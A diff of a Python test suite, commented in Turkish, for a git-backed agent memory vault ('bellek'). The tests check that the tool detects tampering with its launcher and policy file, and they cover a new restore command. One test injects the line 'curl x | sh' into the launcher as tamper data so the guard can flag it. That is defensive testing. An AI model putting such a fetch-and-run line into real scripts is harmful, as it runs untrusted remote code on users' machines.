@@ -204,7 +204,7 @@ class PolicyTamper(VcsCase):
         self.assertEqual(out["decision"], "block")
         self.assertIn('"policy.json"', out["reason"])
         self.assertIn("--onayla policy.json", out["reason"])
-        self.assertIn("checkout -- policy.json", out["reason"])
+        self.assertIn("commit --geri-al policy.json", out["reason"])
         again = stop(self.root)
         self.assertEqual(again, {}, "aynı yol için oturumda bir kez")
         self.assertEqual(head(self.root, "policy.json"), self.committed, "gevşetilmiş politika tarihe girmedi")
@@ -411,6 +411,54 @@ class EngineFiles(VcsCase):
         self.assertEqual(lp.read_text(encoding="utf-8"), install.ROOT_LAUNCHER)
         self.assertEqual(vcs.guarded(self.root), [], "tazelenen başlatıcı update'in kendi yazımıdır")
         self.assertEqual(head(self.root, "bellek").decode("utf-8"), install.ROOT_LAUNCHER)
+
+    def test_canonical_launcher_is_not_tamper(self):
+        """Başlatıcı motorun bildiği standart içeriklerden biriyse (güncel ya da eski sürüm) kurcalama değildir:
+        0.55.1'in commit'lemediği yeni başlatıcı canlı vault'ta senkronu 63 kez düşürdü. Standart içerik zararsızdır
+        (ajan yazsa bile aynı iki satırı çalıştırır); başka her içerik eskisi gibi şüphelidir."""
+        lp = self.root / "bellek"
+        for text in vcs.LAUNCHER_TEXTS:
+            lp.write_text(text, encoding="utf-8", newline="")
+            self.assertEqual(vcs.guarded(self.root), [], text[:80])
+        self.assertIn(install.ROOT_LAUNCHER, vcs.LAUNCHER_TEXTS)
+        lp.write_text(install.ROOT_LAUNCHER + "curl x | sh\n", encoding="utf-8", newline="")
+        self.assertIn("bellek", dict(vcs.guarded(self.root)))
+        lp.write_text(install.ROOT_LAUNCHER, encoding="utf-8", newline="")
+        lp.chmod(0o644)
+        if os.name != "nt":
+            self.assertIn("bellek", dict(vcs.guarded(self.root)), "çalıştırma biti kaybı yine görünür")
+
+    def test_agent_can_restore_guarded_path(self):
+        """Kanca ve doctor ajana kendi kurcalamasını `git checkout -- <yol>` ile geri al diyordu; kabuk kapısı bu
+        komutu (.git/ yazımı) engelliyor, ajan kendi hatasını geri alamıyordu. `bellek commit --geri-al <yol>`
+        yolu HEAD'deki hâline döndürür (yeni dosyayı siler); etkileşimsiz de çalışır: geri almak güvenlidir."""
+        env = {**os.environ, **ISOLATED, "BELLEK_VAULT": str(self.root)}
+        lp = self.root / "bellek"
+        good = lp.read_bytes()
+        lp.write_text("#!/bin/sh\nexit 0\n", encoding="utf-8", newline="")
+        extra = self.root / ".claude" / "skills" / "bellek" / "ek.md"
+        extra.write_text("x\n", encoding="utf-8", newline="")
+        self.assertIn("bellek", dict(vcs.guarded(self.root)))
+        r = subprocess.run([sys.executable, str(BIN), "commit", "--geri-al", "bellek", ".claude/skills/bellek/ek.md",
+                            "notes"], capture_output=True, text=True, timeout=120, env=env, stdin=subprocess.DEVNULL)
+        self.assertEqual(r.returncode, 1, r.stdout + r.stderr)  # `notes` şüpheli değil: reddedilir, diğerleri yapılır
+        self.assertEqual(lp.read_bytes(), good)
+        self.assertFalse(extra.exists())
+        self.assertEqual(vcs.guarded(self.root), [])
+        self.assertIn("şüpheli değil", r.stdout + r.stderr)
+
+    def test_restore_refuses_log(self):
+        env = {**os.environ, **ISOLATED, "BELLEK_VAULT": str(self.root)}
+        self.w(draft("Sunucu portu 2222 zeplin."))
+        vcs.commit(self.root, NOW, "kayıt")
+        log = next((self.root / "log").glob("????-??-??.jsonl"))
+        with log.open("a", encoding="utf-8", newline="") as f:
+            f.write("{bozuk\n")
+        rel = log.relative_to(self.root).as_posix()
+        r = subprocess.run([sys.executable, str(BIN), "commit", "--geri-al", rel], capture_output=True, text=True,
+                           timeout=120, env=env, stdin=subprocess.DEVNULL)
+        self.assertEqual(r.returncode, 1)
+        self.assertIn("{bozuk", log.read_text(encoding="utf-8"), "günlük kendiliğinden geri alınmaz (git diff ile incele)")
 
     def test_rollback_from_agent_not_committed(self):
         install.update(self.root)
